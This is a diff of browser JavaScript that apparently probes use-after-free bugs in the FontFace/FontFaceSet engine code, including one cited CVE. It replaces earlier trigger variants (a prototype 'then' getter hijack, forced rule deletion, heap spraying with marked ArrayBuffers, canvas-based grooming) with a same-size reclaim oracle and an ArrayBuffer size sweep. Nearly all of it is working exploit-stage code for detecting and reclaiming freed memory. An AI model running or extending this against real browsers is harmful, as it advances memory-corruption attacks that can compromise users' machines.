@@ -187,460 +187,323 @@
       return Promise.resolve(false);
     }
 
-    function makeCarrier(id, prefill) {
-      var ab = new ArrayBuffer(CARRIER_SIZE);
-      var v = new Uint8Array(ab);
-      if (prefill) {
-        put32(v, MAX_OP_OFFSET, 512);
-        v[STATUS_OFFSET] = 3;
-      }
-      put32(v, ID_OFFSET, id >>> 0);
-      return v;
+    /* ---------- v3 helpers ---------- */
+    var thenInstalled = false;
+    function installThen(getter) {
+      try {
+        Object.defineProperty(FontFace.prototype, "then", { configurable: true, get: getter, set: function () {} });
+        thenInstalled = true;
+        return true;
+      } catch (e) { return false; }
+    }
+    function uninstallThen() {
+      if (!thenInstalled) return;
+      thenInstalled = false;
+      try { delete FontFace.prototype.then; } catch (e) {}
+    }
+    function safeStr(fn, dflt) {
+      try {
+        var v = fn();
+        return (v === undefined || v === null) ? String(dflt) : String(v);
+      } catch (e) { return "ERR:" + errStr(e); }
     }
 
-    /* Generic trigger runner for variants A/B (FontFaceSet::load UAF). */
-    function runLoadVariant(tag, opts) {
-      return new Promise(function (resolveVariant) {
-        var finished = false;
-        var carriers = [];
-        var carrierIds = [];
-        var contexts = [];
-        var controls = [];
-        var fontSets = [];
-        var postStrings = [];
-        var styleEl = null;
-        var A = null;
-        var firedCount = 0;
-        var jobCount = 0;
-        var firedThis = [];
-        var mutated = false;
-        var timers = [];
+    /* ---------- D: same-size FontFace reclaim oracle ----------
+     * Upstream bug 312202 trigger with src:url(nonexistent-font.woff) for the
+     * CSS face. In the .then getter: deleteRule(0) + force layout frees the
+     * CSS CSSFontFace. Then allocate new FontFace objects: each owns a fresh
+     * 192-byte CSSFontFace from the same fastMalloc class, so the first one
+     * should land in the freed slot if the UAF is live.
+     * Readout: faces returned by document.fonts.load()
+     *   - includes one of our Y faces, or promise hangs on Y -> UAF live
+     *   - [CSS wrapper, A] resolves fast, Y untouched     -> not freed / patched
+     */
+    function runReclaimOracle(tag) {
+      return new Promise(function (resolveV) {
         var t0 = Date.now();
+        var fam = "rq" + Math.random().toString(36).slice(2, 7) + tag;
+        var yNames = [];
+        for (var yi = 0; yi < 64; yi++) yNames.push("y" + yi + fam);
+        var styleEl = null, A = null;
+        var fired = 0, done = false, resolved = false, hit = -1;
+        var ys = [];
+        var keep = { tag: tag, style: null, A: null, ys: ys };
+        var timers = [];
 
-        function clearTimers() {
+        function yStates() {
+          var st = [];
+          for (var i = 0; i < ys.length && i < 10; i++) st.push(safeStr(function () { return ys[i].status; }, "?"));
+          return st.join(",");
+        }
+        function finish(reason, positive) {
+          if (done) return;
+          done = true;
           for (var i = 0; i < timers.length; i++) { try { clearTimeout(timers[i]); } catch (e) {} }
+          uninstallThen();
+          try { if (styleEl && styleEl.parentNode) styleEl.parentNode.removeChild(styleEl); } catch (e1) {}
+          try { if (A) document.fonts.delete(A); } catch (e2) {}
+          keep.style = styleEl; keep.A = A;
+          window.__fontProbeKeep.push(keep);
+          log("FONT3-D-DONE", "v=" + tag + " reason=" + reason + " positive=" + (positive ? 1 : 0) + " ms=" + (Date.now() - t0));
+          flush();
+          resolveV(positive);
         }
 
-        function scanNow(phase, quietClean) {
-          if (mutated) return true;
-          var modified = 0, tableNZ = 0, wrapNZ = 0, stChg = 0, opBad = 0;
-          var details = [];
-          for (var i = 0; i < carriers.length; i++) {
-            var v = carriers[i], id = carrierIds[i];
-            var changed = 0, diffs = [];
-            for (var o = 0; o < CARRIER_SIZE; o++) {
-              var exp = 0;
-              if (o === MAX_OP_OFFSET) exp = 0x00;
-              else if (o === MAX_OP_OFFSET + 1) exp = 0x02;
-              else if (o === STATUS_OFFSET) exp = 3;
-              else if (o >= ID_OFFSET && o <= ID_OFFSET + 3) exp = (id >>> (8 * (o - ID_OFFSET))) & 255;
-              if (v[o] !== exp) {
-                changed++;
-                if (diffs.length < 16) diffs.push(o + ":" + v[o].toString(16));
-              }
-            }
-            var t = qword(v, TABLE_OFFSET), w = qword(v, WRAPPER_OFFSET);
-            if (t !== 0n) tableNZ++;
-            if (w !== 0n) wrapNZ++;
-            if (v[STATUS_OFFSET] !== 3) stChg++;
-            if (read32(v, MAX_OP_OFFSET) !== 512) opBad++;
-            if (changed) {
-              modified++;
-              if (details.length < 8) details.push("i" + i + "[" + diffs.join(",") + "] t=" + hex64(t) + " w=" + hex64(w) + " st=" + v[STATUS_OFFSET]);
-            }
-          }
-          if (modified > 0) {
-            mutated = true;
-            log("FONT2-SCAN-MUTATION", "v=" + tag + " phase=" + phase + " carriers=" + carriers.length +
-              " modified=" + modified + " tableNZ=" + tableNZ + " wrapNZ=" + wrapNZ +
-              " stChg=" + stChg + " opBad=" + opBad + " fired=" + firedCount + " job=" + jobCount +
-              " ms=" + (Date.now() - t0) + " | " + details.join(" ; "));
-            flush();
-            return true;
-          }
-          if (!quietClean) {
-            log("FONT2-SCAN-CLEAN", "v=" + tag + " phase=" + phase + " carriers=" + carriers.length +
-              " modified=0 fired=" + firedCount + " job=" + jobCount +
-              " tableNZ=0 wrapNZ=0 stChg=0 opBad=0 ms=" + (Date.now() - t0));
-            flush();
-          }
-          return false;
-        }
-
-        function finish(phase) {
-          if (finished) return;
-          finished = true;
-          clearTimers();
-          scanNow(phase, false);
-          try { delete FontFace.prototype.then; } catch (e1) {}
-          if (!mutated && A) {
-            try { document.fonts.delete(A); } catch (e2) {}
-          }
-          window.__fontProbeKeep.push({ tag: tag, carriers: carriers, contexts: contexts, controls: controls, fontSets: fontSets, postStrings: postStrings, style: styleEl, face: A });
-          resolveVariant(mutated);
-        }
-
-        // ---- pre-groom (variant B) ----
-        if (opts.groom) {
-          try {
-            var nonce = (((Date.now() >>> 0) & 0x7ff) << 1) >>> 0;
-            var b0 = (0x00100000 + nonce) >>> 0;
-            var DASH = [
-              float64_from_bits(0, b0), float64_from_bits(0, 0x00400000), 0, 0,
-              float64_from_bits(0, b0), float64_from_bits(0, 0x00400000), 0, 0, 0, 0
-            ];
-            var okCtx = 0;
-            for (var pg = 0; pg < GROOM_PAIRS; pg++) {
-              var canvas = document.createElement("canvas");
-              canvas.width = 0;
-              canvas.height = 0;
-              var context = canvas.getContext("2d");
-              if (!context) break;
-              if (context.getLineDash().length !== 0 || context.lineWidth !== 1) break;
-              context.save();
-              context.lineWidth = 2;
-              context.restore();
-              if (context.lineWidth !== 1 || context.getLineDash().length !== 0) break;
-              context.setLineDash(DASH);
-              contexts.push(context);
-              okCtx++;
-            }
-            for (var ctl = 0; ctl < 8; ctl++) {
-              var ctrl = new Uint8Array(new ArrayBuffer(CARRIER_SIZE));
-              put32(ctrl, MAX_OP_OFFSET, 512);
-              ctrl[STATUS_OFFSET] = 3;
-              controls.push(ctrl);
-            }
-            for (var fs = 0; fs < 3; fs++) { try { fontSets.push(new FontFaceSet([])); } catch (eFs) {} }
-            log("FONT2-GROOM", "v=" + tag + " ctx=" + okCtx + " controls=" + controls.length + " sets=" + fontSets.length);
-            flush();
-          } catch (eG) {
-            log("FONT2-GROOM-ERR", "v=" + tag + " " + errStr(eG));
-            flush();
-          }
-        }
-
-        // ---- setup: CSS face first, then JS face A, then eager A.loaded ----
-        var fam = "fz" + Math.random().toString(36).slice(2, 7) + tag;
         try {
           styleEl = document.createElement("style");
-          styleEl.id = "fp2style_" + tag;
-          styleEl.textContent = "@font-face{font-family:" + fam + ";src:local(Arial);unicode-range:U+0042;}";
+          styleEl.id = "fp3d_" + tag;
+          styleEl.textContent = "@font-face{font-family:" + fam + ";src:url(nonexistent-font.woff);unicode-range:U+0042;}";
           document.head.appendChild(styleEl);
-          void document.body.offsetHeight;
+          void document.body.offsetTop;
           A = new FontFace(fam, "local(Helvetica)", { unicodeRange: "U+0041" });
           document.fonts.add(A);
           void A.loaded;
-          log("FONT2-SETUP", "v=" + tag + " fam=" + fam + " groom=" + (opts.groom ? 1 : 0) + " remove=" + opts.removeMode + " carriers=" + opts.carriers);
+          keep.style = styleEl; keep.A = A;
+          log("FONT3-D-SETUP", "v=" + tag + " fam=" + fam + " status=" + safeStr(function () { return A.status; }, "?"));
           flush();
-        } catch (eSetup) {
-          log("FONT2-SETUP-ERR", "v=" + tag + " " + errStr(eSetup));
+        } catch (eS) {
+          log("FONT3-D-SETUP-ERR", "v=" + tag + " " + errStr(eS));
           flush();
-          resolveVariant(false);
+          resolveV(false);
           return;
         }
 
-        // ---- install then getter ----
-        try {
-          Object.defineProperty(FontFace.prototype, "then", {
-            configurable: true,
-            get: function () {
-              firedCount++;
-              var self = this;
-              var info = "?";
-              try {
-                var famT = "?";
-                try { famT = String(self.family); } catch (eF) {}
-                var stT = "?";
-                try { stT = String(self.status); } catch (eS) {}
-                info = famT + "/" + stT;
-                if (firedThis.length < 6) firedThis.push(info);
-              } catch (eI) {}
-              if (firedCount === 1) {
-                try {
-                  if (opts.removeMode === "deleteRule") {
-                    var sheet = styleEl.sheet;
-                    if (sheet && sheet.cssRules && sheet.cssRules.length) sheet.deleteRule(0);
-                  } else if (opts.removeMode === "removeChild") {
-                    if (styleEl.parentNode) styleEl.parentNode.removeChild(styleEl);
-                  } else {
-                    try { var sh2 = styleEl.sheet; if (sh2 && sh2.cssRules && sh2.cssRules.length) sh2.deleteRule(0); } catch (eD) {}
-                    if (styleEl.parentNode) styleEl.parentNode.removeChild(styleEl);
-                  }
-                } catch (eRm) {
-                  log("FONT2-REMOVE-ERR", "v=" + tag + " " + errStr(eRm));
-                }
-                try {
-                  void document.body.offsetTop;
-                  void document.body.offsetHeight;
-                  void document.documentElement.offsetHeight;
-                  void document.documentElement.clientHeight;
-                } catch (eL) {}
-                try {
-                  for (var i = 0; i < opts.carriers; i++) {
-                    var id = (0x63000000 + i) >>> 0;
-                    carriers.push(makeCarrier(id, true));
-                    carrierIds.push(id);
-                  }
-                } catch (eSp) {
-                  log("FONT2-SPRAY-ERR", "v=" + tag + " " + errStr(eSp));
-                }
-                if (opts.postGroom && contexts.length) {
-                  try {
-                    for (var t = 0; t < contexts.length; t++) {
-                      var chars = new Array(60);
-                      for (var c = 0; c < 60; c++) {
-                        var m = c % 32;
-                        var v0 = (m === 4 || m === 13) ? 1 : 0;
-                        if (c === 55) v0 = t & 255;
-                        if (c === 56) v0 = 2;
-                        chars[c] = String.fromCharCode(v0);
-                      }
-                      postStrings.push(String.fromCharCode.apply(null, chars));
-                      contexts[t].save();
-                      contexts[t].lineWidth = 2;
-                    }
-                  } catch (ePG) {
-                    log("FONT2-POSTGROOM-ERR", "v=" + tag + " " + errStr(ePG));
-                  }
-                }
-                var rulesLeft = -1;
-                try { if (styleEl && styleEl.sheet) rulesLeft = styleEl.sheet.cssRules.length; } catch (eRL) {}
-                log("FONT2-GETTER", "v=" + tag + " fire=1 this=" + info + " carriers=" + carriers.length +
-                  " rulesLeft=" + rulesLeft + " styleDetached=" + (!styleEl.parentNode ? 1 : 0) + " ms=" + (Date.now() - t0));
-                flush();
-                return function (res, rej) {
-                  jobCount++;
-                  scanNow("job", false);
-                  try { if (typeof res === "function") res(self); } catch (eR) {}
-                };
-              }
-              if (firedCount <= 6) log("FONT2-GETTER-EXTRA", "v=" + tag + " fire=" + firedCount + " this=" + info);
-              return undefined;
-            },
-            set: function () {}
-          });
-        } catch (eDef) {
-          log("FONT2-DEFINE-ERR", "v=" + tag + " " + errStr(eDef));
+        var okDef = installThen(function () {
+          fired++;
+          var self = this;
+          var info = safeStr(function () { return self.family; }, "?") + "/" + safeStr(function () { return self.status; }, "?");
+          if (fired === 1 && self === A) {
+            try {
+              styleEl.sheet.deleteRule(0);
+              void document.body.offsetTop;
+              void document.body.offsetHeight;
+              void document.documentElement.offsetHeight;
+            } catch (eF) {}
+            for (var i = 0; i < yNames.length; i++) {
+              try { ys.push(new FontFace(yNames[i], "local(Helvetica)", { unicodeRange: "U+0041" })); } catch (eY) {}
+            }
+            log("FONT3-D-GETTER", "fire=1 this=" + info + " ys=" + ys.length + " rulesLeft=" + safeStr(function () { return styleEl.sheet.cssRules.length; }, "?") + " ms=" + (Date.now() - t0));
+            flush();
+            return undefined;
+          }
+          if (fired <= 6) log("FONT3-D-GETTER-EXTRA", "fire=" + fired + " this=" + info);
+          return undefined;
+        });
+        if (!okDef) {
+          log("FONT3-D-DEFINE-ERR", "v=" + tag);
           flush();
-          resolveVariant(false);
+          resolveV(false);
           return;
         }
 
-        // ---- trigger ----
         var p = null;
         try {
           p = document.fonts.load("1em " + fam, "AB");
-          log("FONT2-LOAD-CALLED", "v=" + tag + " firedAfterCall=" + firedCount + " job=" + jobCount + " promise=" + (p && typeof p.then));
+          log("FONT3-D-LOAD-CALLED", "v=" + tag + " firedAfterCall=" + fired + " promise=" + (p && typeof p.then));
           flush();
-        } catch (eLoad) {
-          log("FONT2-LOAD-THREW", "v=" + tag + " " + errStr(eLoad));
+        } catch (eL) {
+          log("FONT3-D-LOAD-THREW", "v=" + tag + " " + errStr(eL));
           flush();
         }
         if (p && typeof p.then === "function") {
           try {
-            p.then(
-              function (faces) {
-                log("FONT2-LOAD-RESOLVED", "v=" + tag + " faces=" + (faces ? faces.length : "null") + " fired=" + firedCount + " job=" + jobCount);
-                finish("resolve");
-              },
-              function (err) {
-                log("FONT2-LOAD-REJECTED", "v=" + tag + " err=" + errStr(err) + " fired=" + firedCount + " job=" + jobCount);
-                finish("reject");
+            p.then(function (faces) {
+              resolved = true;
+              var names = [];
+              var n = faces ? faces.length : 0;
+              for (var i = 0; i < n; i++) {
+                var f = faces[i];
+                names.push(safeStr(function () { return f.family; }, "?") + ":" + safeStr(function () { return f.status; }, "?"));
+                for (var j = 0; j < ys.length; j++) if (f === ys[j] && hit < 0) hit = j;
               }
-            );
-          } catch (eThen) {
-            log("FONT2-PROMISE-ERR", "v=" + tag + " " + errStr(eThen));
+              log("FONT3-D-RESOLVED", "v=" + tag + " faces=" + n + " names=" + names.join(",") + " reclaimY=" + hit + " fired=" + fired + " ms=" + (Date.now() - t0));
+              log("FONT3-D-YSTATUS", "v=" + tag + " y=" + yStates());
+              flush();
+              finish("resolved", hit >= 0);
+            }, function (err) {
+              log("FONT3-D-REJECTED", "v=" + tag + " err=" + errStr(err) + " fired=" + fired + " ms=" + (Date.now() - t0));
+              flush();
+              finish("rejected", false);
+            });
+          } catch (eT) {
+            log("FONT3-D-THEN-ERR", "v=" + tag + " " + errStr(eT));
           }
         }
-        timers.push(setTimeout(function () { scanNow("t200", true); }, 200));
-        timers.push(setTimeout(function () { scanNow("t700", true); }, 700));
         timers.push(setTimeout(function () {
-          if (!finished) {
-            log("FONT2-TIMEOUT", "v=" + tag + " fired=" + firedCount + " job=" + jobCount + " firedThis=" + firedThis.join("|"));
-            finish("final");
+          if (done) return;
+          if (!resolved) {
+            log("FONT3-D-HANG", "v=" + tag + " resolved=0 fired=" + fired + " ms=" + (Date.now() - t0));
+            log("FONT3-D-HANG-Y", "v=" + tag + " y=" + yStates());
+            flush();
+            finish("hang", true);
           }
-        }, 1800));
+        }, 1300));
       });
     }
 
-    /* Variant C: CSSFontFace iterateClients UAF (CVE-2026-43715, Khal0da V974B). */
-    function runIterateVariant(tag) {
-      return new Promise(function (resolveVariant) {
-        var finished = false;
-        var carriers = [];
-        var carrierIds = [];
-        var styleEl = null;
-        var FACE = null;
-        var RULE = null;
-        var fired = 0;
-        var mutated = false;
-        var timers = [];
+    /* ---------- E: zeroed ArrayBuffer size sweep ---------- */
+    function runSweepOne(tag, size, count) {
+      return new Promise(function (resolveV) {
         var t0 = Date.now();
+        var fam = "sw" + Math.random().toString(36).slice(2, 7) + tag;
+        var styleEl = null, A = null;
+        var fired = 0, done = false, mutated = false, resolved = false;
+        var carriers = [];
+        var timers = [];
 
-        function clearTimers() { for (var i = 0; i < timers.length; i++) { try { clearTimeout(timers[i]); } catch (e) {} } }
-
-        function scanNow(phase, quietClean) {
+        function scan(phase, verbose) {
           if (mutated) return true;
-          var modified = 0, st3 = 0, ptr88 = 0, ptr104 = 0;
-          var details = [];
+          var changedCarriers = 0, totalNZ = 0, detail = [];
           for (var i = 0; i < carriers.length; i++) {
-            var v = carriers[i], id = carrierIds[i];
-            var changed = 0, diffs = [];
-            for (var o = 0; o < CARRIER_SIZE; o++) {
-              var exp = 0;
-              if (o >= ID_OFFSET && o <= ID_OFFSET + 3) exp = (id >>> (8 * (o - ID_OFFSET))) & 255;
-              if (v[o] !== exp) {
-                changed++;
-                if (diffs.length < 16) diffs.push(o + ":" + v[o].toString(16));
+            var v = carriers[i];
+            var nz = 0, first = -1;
+            for (var o = 0; o < size; o++) {
+              if (v[o] !== 0) {
+                nz++;
+                if (first < 0) first = o;
+                if (detail.length < 16) detail.push("i" + i + "@" + o + "=" + v[o].toString(16));
               }
             }
-            var t = qword(v, TABLE_OFFSET), w = qword(v, WRAPPER_OFFSET);
-            if (t !== 0n) ptr88++;
-            if (w !== 0n) ptr104++;
-            if (v[STATUS_OFFSET] !== 0) st3++;
-            if (changed) {
-              modified++;
-              if (details.length < 8) details.push("i" + i + "[" + diffs.join(",") + "] t=" + hex64(t) + " w=" + hex64(w) + " st=" + v[STATUS_OFFSET]);
+            if (nz > 0) {
+              changedCarriers++;
+              totalNZ += nz;
+              if (detail.length < 26) {
+                var qs = [];
+                for (var qo = 0; qo + 8 <= size && qo < 192; qo += 8) {
+                  var q = 0n;
+                  for (var k = 7; k >= 0; k--) q = (q << 8n) | BigInt(v[qo + k]);
+                  if (q !== 0n) qs.push(qo + ":0x" + q.toString(16));
+                }
+                detail.push("i" + i + "Q[" + qs.slice(0, 12).join(",") + "]");
+              }
             }
           }
-          if (modified > 0) {
+          if (changedCarriers > 0) {
             mutated = true;
-            log("FONT2-ITER-MUTATION", "v=" + tag + " phase=" + phase + " carriers=" + carriers.length +
-              " modified=" + modified + " stNZ=" + st3 + " ptr88=" + ptr88 + " ptr104=" + ptr104 +
-              " fired=" + fired + " ms=" + (Date.now() - t0) + " | " + details.join(" ; "));
+            log("FONT3-E-MUTATION", "v=" + tag + " size=" + size + " phase=" + phase + " carriers=" + carriers.length + " changed=" + changedCarriers + " nz=" + totalNZ + " fired=" + fired + " ms=" + (Date.now() - t0) + " | " + detail.join(" ; "));
             flush();
             return true;
           }
-          if (!quietClean) {
-            log("FONT2-ITER-CLEAN", "v=" + tag + " phase=" + phase + " carriers=" + carriers.length +
-              " modified=0 fired=" + fired + " stNZ=0 ptr88=0 ptr104=0 ms=" + (Date.now() - t0));
+          if (verbose) {
+            log("FONT3-E-CLEAN", "v=" + tag + " size=" + size + " phase=" + phase + " carriers=" + carriers.length + " fired=" + fired + " resolved=" + (resolved ? 1 : 0) + " ms=" + (Date.now() - t0));
             flush();
           }
           return false;
         }
 
-        function finish(phase) {
-          if (finished) return;
-          finished = true;
-          clearTimers();
-          scanNow(phase, false);
-          try { delete FontFace.prototype.then; } catch (e1) {}
-          if (!mutated) {
-            try { if (styleEl && styleEl.parentNode) styleEl.parentNode.removeChild(styleEl); } catch (e2) {}
-            try { if (FACE) document.fonts.delete(FACE); } catch (e3) {}
-          }
-          window.__fontProbeKeep.push({ tag: tag, carriers: carriers, style: styleEl, face: FACE });
-          resolveVariant(mutated);
+        function finish(reason, positive) {
+          if (done) return;
+          done = true;
+          for (var i = 0; i < timers.length; i++) { try { clearTimeout(timers[i]); } catch (e) {} }
+          uninstallThen();
+          try { if (styleEl && styleEl.parentNode) styleEl.parentNode.removeChild(styleEl); } catch (e1) {}
+          try { if (A) document.fonts.delete(A); } catch (e2) {}
+          window.__fontProbeKeep.push({ tag: tag, size: size, carriers: carriers, style: styleEl, A: A });
+          resolveV(positive);
+        }
+
+        function finishMutatedOnTimer() {
+          // give sendBeacon time to leave before touching anything else
+          timers.push(setTimeout(function () { finish("mutation", true); }, 120));
         }
 
         try {
-          var fam = "it" + Math.random().toString(36).slice(2, 7) + tag;
           styleEl = document.createElement("style");
-          styleEl.id = "fpitstyle_" + tag;
-          styleEl.textContent = "@font-face { font-family: '" + fam + "'; src: local('Arial'); }";
+          styleEl.id = "fp3e_" + tag;
+          styleEl.textContent = "@font-face{font-family:" + fam + ";src:url(nonexistent-font.woff);unicode-range:U+0042;}";
           document.head.appendChild(styleEl);
-          document.body.offsetHeight;
-          RULE = styleEl.sheet.cssRules[0];
-          var it = document.fonts.values(), e;
-          while (!(e = it.next()).done) {
-            if (String(e.value.family).replace(/['"]/g, "") === fam) { FACE = e.value; break; }
-          }
-          if (!FACE) {
-            log("FONT2-ITER-SETUP-ERR", "v=" + tag + " no CSS face");
-            flush();
-            resolveVariant(false);
-            return;
-          }
-          log("FONT2-ITER-SETUP", "v=" + tag + " fam=" + fam + " status=" + FACE.status);
+          void document.body.offsetTop;
+          A = new FontFace(fam, "local(Helvetica)", { unicodeRange: "U+0041" });
+          document.fonts.add(A);
+          void A.loaded;
+        } catch (eS) {
+          log("FONT3-E-SETUP-ERR", "v=" + tag + " size=" + size + " " + errStr(eS));
           flush();
-        } catch (eSetup) {
-          log("FONT2-ITER-SETUP-ERR", "v=" + tag + " " + errStr(eSetup));
-          flush();
-          resolveVariant(false);
+          resolveV(false);
           return;
         }
 
-        try {
-          Object.defineProperty(FontFace.prototype, "then", {
-            configurable: true,
-            get: function () {
-              fired++;
-              if (fired === 1) {
-                log("FONT2-ITER-GETTER", "v=" + tag + " fire=1 status=" + (FACE ? FACE.status : "?") + " ms=" + (Date.now() - t0));
-                try {
-                  RULE.style.setProperty("font-weight", "bold");
-                  document.body.offsetHeight;
-                } catch (eAd) {
-                  log("FONT2-ITER-ADOPT-ERR", "v=" + tag + " " + errStr(eAd));
-                }
-                try {
-                  for (var i = 0; i < 600; i++) {
-                    var id = (0x64000000 + i) >>> 0;
-                    var v = makeCarrier(id, false); // zeroed + id marker
-                    carriers.push(v);
-                    carrierIds.push(id);
-                  }
-                } catch (eSp) {
-                  log("FONT2-ITER-SPRAY-ERR", "v=" + tag + " " + errStr(eSp));
-                }
-                log("FONT2-ITER-FREE", "v=" + tag + " carriers=" + carriers.length + " ms=" + (Date.now() - t0));
-                flush();
-              }
-              return undefined;
-            },
-            set: function () {}
-          });
-        } catch (eDef) {
-          log("FONT2-ITER-DEFINE-ERR", "v=" + tag + " " + errStr(eDef));
+        var okDef = installThen(function () {
+          fired++;
+          if (fired === 1 && this === A) {
+            try {
+              styleEl.sheet.deleteRule(0);
+              void document.body.offsetTop;
+              void document.body.offsetHeight;
+              void document.documentElement.offsetHeight;
+            } catch (eF) {}
+            for (var i = 0; i < count; i++) {
+              try {
+                var ab = new ArrayBuffer(size);
+                var v = new Uint8Array(ab);
+                v.fill(0);
+                carriers.push(v);
+              } catch (eA) { break; }
+            }
+            log("FONT3-E-GETTER", "v=" + tag + " size=" + size + " carriers=" + carriers.length + " ms=" + (Date.now() - t0));
+            flush();
+            return undefined;
+          }
+          return undefined;
+        });
+        if (!okDef) {
+          log("FONT3-E-DEFINE-ERR", "v=" + tag + " size=" + size);
           flush();
-          resolveVariant(false);
+          resolveV(false);
           return;
         }
 
         var p = null;
         try {
-          var eager = FACE.loaded;
-          log("FONT2-ITER-EAGER", "v=" + tag + " type=" + (eager && eager.constructor ? eager.constructor.name : typeof eager));
-          p = FACE.load();
-          log("FONT2-ITER-LOAD", "v=" + tag + " firedAfterCall=" + fired + " promise=" + (p && typeof p.then));
-          flush();
-        } catch (eLoad) {
-          log("FONT2-ITER-LOAD-ERR", "v=" + tag + " " + errStr(eLoad));
-          flush();
+          p = document.fonts.load("1em " + fam, "AB");
+        } catch (eL) {
+          log("FONT3-E-LOAD-THREW", "v=" + tag + " size=" + size + " " + errStr(eL));
         }
-        function after(phase) {
-          log("FONT2-ITER-AFTER", "v=" + tag + " phase=" + phase + " fired=" + fired + " ms=" + (Date.now() - t0));
-          scanNow(phase, false);
-          if (!mutated) {
-            timers.push(setTimeout(function () { if (!finished) finish("t300"); }, 300));
-          } else {
-            finish(phase);
-          }
-        }
+        if (scan("sync", false)) { finishMutatedOnTimer(); return; }
         if (p && typeof p.then === "function") {
-          try { p.then(function () { after("resolve"); }, function (err) { log("FONT2-ITER-REJECT", "v=" + tag + " " + errStr(err)); after("reject"); }); }
-          catch (eT) { log("FONT2-ITER-THEN-ERR", "v=" + tag + " " + errStr(eT)); }
-        } else {
-          log("FONT2-ITER-NOPROMISE", "v=" + tag);
-          timers.push(setTimeout(function () { after("nopromise"); }, 100));
+          try {
+            p.then(function () {
+              resolved = true;
+              if (!mutated && !done) { if (scan("resolve", false)) finishMutatedOnTimer(); }
+            }, function (err) {
+              resolved = true;
+              if (!mutated && !done) log("FONT3-E-REJECTED", "v=" + tag + " size=" + size + " err=" + errStr(err));
+            });
+          } catch (eT) {}
         }
-        timers.push(setTimeout(function () { scanNow("t120", true); }, 120));
+        timers.push(setTimeout(function () { if (!done && !mutated) { if (scan("t60", false)) finishMutatedOnTimer(); } }, 60));
         timers.push(setTimeout(function () {
-          if (!finished) { log("FONT2-ITER-TIMEOUT", "v=" + tag + " fired=" + fired); finish("final"); }
-        }, 1500));
+          if (done) return;
+          if (!mutated) scan("t220", true);
+          if (mutated) finishMutatedOnTimer();
+          else finish("clean", false);
+        }, 220));
       });
     }
 
-    // ---- run variants in order, stop on first mutation ----
+    function runSweep(tag, sizes, count) {
+      return (async function () {
+        for (var si = 0; si < sizes.length; si++) {
+          var size = sizes[si];
+          var r = await runSweepOne(tag + "x" + size, size, count);
+          if (r) return true;
+        }
+        return false;
+      })();
+    }
+
+    // ---- v3 run order ----
     return (async function () {
-      var a = await runLoadVariant("A", { groom: false, postGroom: false, removeMode: "deleteRule", carriers: 2000 });
-      if (a) return true;
-      var b = await runLoadVariant("B", { groom: true, postGroom: true, removeMode: "removeChild", carriers: 2000 });
-      if (b) return true;
-      var c = await runIterateVariant("C");
-      return c;
+      log("FONT3-BEGIN", "D=reclaim-oracle E=size-sweep");
+      flush();
+      var d = await runReclaimOracle("D");
+      if (d) return true;
+      var e = await runSweep("E", [112, 128, 144, 160, 176, 192, 208, 224, 240, 256, 288, 320, 352, 384, 416, 448, 480, 512, 576, 640], 1500);
+      log("FONT3-END", "result=" + (e ? "mutation" : "clean"));
+      flush();
+      return e;
     })();
+
   }
 
   window.__runFontProbe = runProbe;
